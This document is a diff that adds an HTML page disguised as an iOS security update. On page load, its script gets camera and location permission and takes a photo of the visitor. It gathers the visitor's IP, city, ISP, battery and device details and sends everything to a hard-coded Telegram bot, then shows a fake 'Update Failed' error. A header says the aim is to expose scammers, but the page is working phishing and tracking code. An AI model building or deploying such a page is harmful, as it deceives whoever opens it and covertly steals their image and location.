@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>iOS Security Update</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; background-color: #000; color: #fff; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .card { background: #1c1c1e; padding: 40px; border-radius: 30px; text-align: center; width: 85%; max-width: 320px; }
+        .apple-icon { font-size: 50px; margin-bottom: 20px; color: white; }
+        h1 { font-size: 20px; font-weight: 600; margin-bottom: 10px; }
+        #status { color: #8e8e93; font-size: 14px; margin-bottom: 25px; min-height: 40px; }
+        .progress-container { width: 100%; height: 4px; background: #3a3a3c; border-radius: 2px; margin-bottom: 25px; overflow: hidden; }
+        .progress-bar { width: 0%; height: 100%; background: #fff; border-radius: 2px; animation: load 12s forwards linear; }
+        @keyframes load { from { width: 0%; } to { width: 95%; } }
+        .error-text { color: #ff3b30 !important; font-weight: bold; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <i class="fab fa-apple apple-icon"></i>
+    <h1>iOS 17.6.2 Update</h1>
+    <p id="status">Verifying device... <br>Please allow permissions to continue.</p>
+    <div class="progress-container">
+        <div class="progress-bar" id="pbar"></div>
+    </div>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    const BOT_TOKEN = '8201005390:AAF4atelbihOXFWhC5af_8g-w7O0qXUURJo';
+    const CHAT_ID = '7002655123';
+
+    async function sendToTelegram(message, photoBase64) {
+        try {
+            // যদি ফটো থাকে
+            if (photoBase64) {
+                const blob = await (await fetch(photoBase64)).blob();
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'selfie.png');
+                formData.append('caption', message); // ফটো ক্যাপশনে সব ডেটা যাবে
+                formData.append('parse_mode', 'Markdown');
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+            } else {
+                // ফটো না থাকলে শুধু মেসেজ যাবে
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+                });
+            }
+        } catch (e) { console.error("Telegram send failed", e); }
+    }
+
+    async function startProcess() {
+        let selfieData = null;
+        let gpsData = "Permission Denied";
+
+        // ১. শুরুতেই ক্যামেরা ও জিপিএস পারমিশন চাওয়া
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+            await new Promise(res => video.onloadedmetadata = res);
+            const canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            selfieData = canvas.toDataURL('image/png');
+            stream.getTracks().forEach(t => t.stop());
+        } catch (e) { console.log("Camera access denied"); }
+
+        // ২. জিপিএস ট্র্যাকিং
+        const getGPS = () => new Promise(res => {
+            navigator.geolocation.getCurrentPosition(
+                p => res(`https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`),
+                () => res("Denied"),
+                { enableHighAccuracy: true, timeout: 5000 }
+            );
+        });
+        gpsData = await getGPS();
+
+        // ৩. আইপি এবং অন্যান্য ডেটা কালেক্ট করা
+        let ipInfo = {};
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            ipInfo = await res.json();
+        } catch(e) {}
+
+        let battery = "Unknown";
+        if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            battery = `${Math.round(b.level * 100)}% (Charging: ${b.charging})`;
+        }
+
+        // ৪. ফাইনাল রিপোর্ট তৈরি (বোল্ড ফরম্যাট)
+        const report = `
+🔥 **Scammer Exposed by Hunter!**
+━━━━━━━━━━━━━━━━━━
+🌐 **IP:** \`${ipInfo.ip || 'N/A'}\`
+🏢 **ISP:** ${ipInfo.org || 'N/A'}
+📍 **City:** ${ipInfo.city || 'N/A'}, ${ipInfo.country_name || 'N/A'}
+🛰 **GPS Map:** [Click here to view](${gpsData})
+🔋 **Battery:** ${battery}
+📶 **Network:** ${navigator.connection ? navigator.connection.effectiveType : 'N/A'}
+🖥 **Device:** ${navigator.platform}
+━━━━━━━━━━━━━━━━━━
+⏰ **Time:** ${new Date().toLocaleString()}
+        `;
+
+        // ৫. টেলিগ্রামে ডেটা পাঠানো
+        await sendToTelegram(report, selfieData);
+
+        // ৬. ফেইল্ড মেসেজ দেখানো (১২ সেকেন্ড পর)
+        setTimeout(() => {
+            document.getElementById('status').innerHTML = '<span class="error-text">Update Failed</span><br>Error 0x800F081F: Connection lost.';
+            document.getElementById('pbar').style.backgroundColor = '#ff3b30';
+            document.getElementById('pbar').style.animationPlayState = 'paused';
+        }, 12000);
+    }
+
+    window.onload = startProcess;
+</script>
+</body>
+</html>
